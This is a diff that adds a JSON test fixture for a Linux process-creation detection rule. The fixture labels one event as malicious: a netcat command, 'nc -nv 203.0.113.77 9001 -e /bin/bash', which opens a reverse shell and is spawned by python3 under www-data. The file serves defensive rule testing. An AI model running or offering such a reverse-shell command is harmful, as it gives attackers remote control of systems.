@@ -1,0 +1,20 @@
+{
+    "metadata": {
+        "description": "The same attack with other values - malicious",
+        "should_match_rules": [
+            "e4bc1c5a-93d7-4f62-b5f8-7a29c3d1e6b0"
+        ],
+        "log_source": {
+            "category": "process_creation",
+            "product": "linux"
+        }
+    },
+    "events": [
+        {
+            "Image": "/usr/bin/nc",
+            "CommandLine": "nc -nv 203.0.113.77 9001 -e /bin/bash",
+            "ParentImage": "/usr/bin/python3",
+            "User": "www-data"
+        }
+    ]
+}
